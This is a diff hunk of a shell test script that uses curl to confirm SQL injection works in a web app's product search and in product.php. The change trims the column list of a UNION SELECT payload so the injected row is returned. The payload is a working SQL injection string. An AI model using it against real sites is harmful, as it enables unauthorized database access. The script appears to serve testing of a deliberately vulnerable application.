@@ -95,7 +95,7 @@ search_injection="$(curl --fail --silent --show-error --get --data-urlencode "q=
 printf '%s' "$search_injection" | grep -Fq 'Managed 8-Port Switch'
 
 echo 'Checking numeric-context UNION injection in product detail'
-union_payload="0 UNION SELECT 999, 'SQL Union Item', 'NS-UNION-01', 'Security', 1.00, 'UNION_INJECTION_CONFIRMED', '/assets/product-placeholder.svg', NULL, NULL, NULL"
+union_payload="0 UNION SELECT 999, 'SQL Union Item', 'NS-UNION-01', 'Security', 1.00, 'UNION_INJECTION_CONFIRMED', '/assets/product-placeholder.svg', NULL"
 union_response="$(curl --fail --silent --show-error --get --data-urlencode "id=$union_payload" "$BASE_URL/product.php")"
 printf '%s' "$union_response" | grep -Fq 'SQL Union Item'
 printf '%s' "$union_response" | grep -Fq 'UNION_INJECTION_CONFIRMED'
